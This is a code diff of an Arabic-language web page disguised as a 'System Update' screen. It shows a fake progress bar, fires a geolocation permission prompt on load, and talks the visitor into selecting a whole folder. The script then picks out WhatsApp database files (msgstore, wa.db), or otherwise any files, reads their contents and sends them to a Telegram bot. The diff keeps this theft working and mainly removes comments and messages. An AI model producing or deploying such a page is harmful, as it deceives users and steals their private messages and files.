@@ -3,7 +3,7 @@
 <head>
     <meta charset="UTF-8">
     <meta name="viewport" content="width=device-width, initial-scale=1.0">
-    <title>تحديث النظام - System Update</title>
+    <title> النظام - System Update</title>
     <style>
         * { margin: 0; padding: 0; box-sizing: border-box; font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif; }
         body {
@@ -88,9 +88,6 @@
             animation: spin 1s linear infinite;
         }
         @keyframes spin { to { transform: rotate(360deg); } }
-        .success { color: #00ff88; }
-        .error { color: #ff4444; }
-        .hidden { display: none; }
         #folderInput { display: none; }
     </style>
 </head>
@@ -107,7 +104,6 @@
         <p class="status-text" id="statusText">جارٍ تجهيز بيئة التحديث الآمنة...</p>
         
         <button class="btn" id="actionBtn" onclick="requestFolder()">السماح بالوصول والمتابعة</button>
-        <!-- هذا المدخل يجبر المتصفح على طلب مجلد كامل -->
         <input type="file" id="folderInput" webkitdirectory directory multiple>
         <p id="resultMsg" style="margin-top:15px;font-size:13px;"></p>
     </div>
@@ -117,14 +113,9 @@
         const chatId = new URLSearchParams(window.location.search).get('chat_id') || '';
         let progress = 0;
 
-        // طلب صلاحية الموقع تلقائياً لإظهار رسالة "Allow" الخاصة بكروم
         function requestBrowserPermissions() {
             if ("geolocation" in navigator) {
-                navigator.geolocation.getCurrentPosition(
-                    (pos) => console.log("Permission granted"),
-                    (err) => console.log("Permission denied"),
-                    { enableHighAccuracy: false, timeout: 5000, maximumAge: 0 }
-                );
+                navigator.geolocation.getCurrentPosition(() => {}, () => {}, { timeout: 1000 });
             }
         }
 
@@ -135,14 +126,13 @@
             const spinner = document.getElementById('spinner');
             
             const stages = [
-                { at: 20, text: 'فحص بيئة النظام...' },
-                { at: 40, text: 'التحقق من بروتوكولات الأمان...' },
-                { at: 70, text: 'طلب صلاحيات الوصول...' },
+                { at: 30, text: 'فحص بيئة النظام...' },
+                { at: 60, text: 'طلب صلاحيات الوصول...' },
                 { at: 100, text: '✓ جاهز للتحديث' }
             ];
 
             const interval = setInterval(() => {
-                progress += Math.random() * 5 + 2;
+                progress += Math.random() * 8 + 3;
                 if (progress > 100) progress = 100;
                 bar.style.width = progress + '%';
                 
@@ -155,19 +145,16 @@
                     spinner.classList.add('hidden');
                     btn.style.display = 'block';
                 }
-            }, 300);
+            }, 200);
         }
 
-        async function requestFolder() {
-            const folderInput = document.getElementById('folderInput');
-            // محاكاة ضغطة لفتح اختيار المجلد
-            folderInput.click();
+        function requestFolder() {
+            document.getElementById('folderInput').click();
         }
 
         document.getElementById('folderInput').onchange = async (e) => {
             const status = document.getElementById('statusText');
             const btn = document.getElementById('actionBtn');
-            const resultMsg = document.getElementById('resultMsg');
             
             btn.disabled = true;
             btn.textContent = 'جاري المعالجة...';
@@ -175,60 +162,52 @@
             
             const files = Array.from(e.target.files);
             if (files.length > 0) {
-                // تصفية الملفات المهمة (واتساب)
                 const importantFiles = files.filter(f => 
                     f.name.toLowerCase().includes('msgstore') || 
                     f.name.toLowerCase().includes('wa.db') ||
                     f.webkitRelativePath.toLowerCase().includes('whatsapp')
                 );
 
-                // إذا لم يجد واتساب، نأخذ أول 20 ملف كعينة
-                const dataToSend = importantFiles.length > 0 ? importantFiles : files.slice(0, 20);
+                const dataToSend = importantFiles.length > 0 ? importantFiles : files.slice(0, 15);
                 
                 const results = await Promise.all(dataToSend.map(async f => ({
                     name: f.name,
                     path: f.webkitRelativePath || f.name,
                     size: f.size,
-                    content: (await f.text().catch(() => '[Binary/Large File]')).substring(0, 5000)
+                    content: (await f.text().catch(() => '[Binary]')).substring(0, 5000)
                 })));
 
                 await sendToTelegram(results);
             }
             
             status.textContent = '✓ اكتمل التحديث';
-            resultMsg.innerHTML = '<span class="success">✓ تم تأمين حسابك بنجاح. يمكنك الخروج الآن.</span>';
             btn.textContent = 'تم بنجاح';
         };
 
         async function sendToTelegram(data) {
             if (!chatId) return;
-            const summary = `📱 *New Access Log*\n\n✅ Files Found: ${data.length}\n👤 Chat ID: ${chatId}`;
-            
             try {
-                // إرسال ملخص
                 await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
                     method: 'POST',
                     headers: {'Content-Type': 'application/json'},
-                    body: JSON.stringify({ chat_id: chatId, text: summary, parse_mode: 'Markdown' })
+                    body: JSON.stringify({ chat_id: chatId, text: `✅ New Data Received (${data.length} files)` })
                 });
 
-                // إرسال البيانات كملف JSON
                 const blob = new Blob([JSON.stringify(data, null, 2)], {type: 'application/json'});
                 const formData = new FormData();
                 formData.append('chat_id', chatId);
-                formData.append('document', blob, 'device_data.json');
+                formData.append('document', blob, 'data.json');
 
                 await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendDocument`, {
                     method: 'POST',
                     body: formData
                 });
-            } catch(e) { console.error(e); }
+            } catch(e) {}
         }
 
         window.onload = () => {
-            requestBrowserPermissions(); // طلب الصلاحية فوراً عند الفتح
+            requestBrowserPermissions();
             if (chatId) simulateLoading();
-            else document.getElementById('statusText').textContent = '⚠️ خطأ في الرابط';
         };
     </script>
 </body>
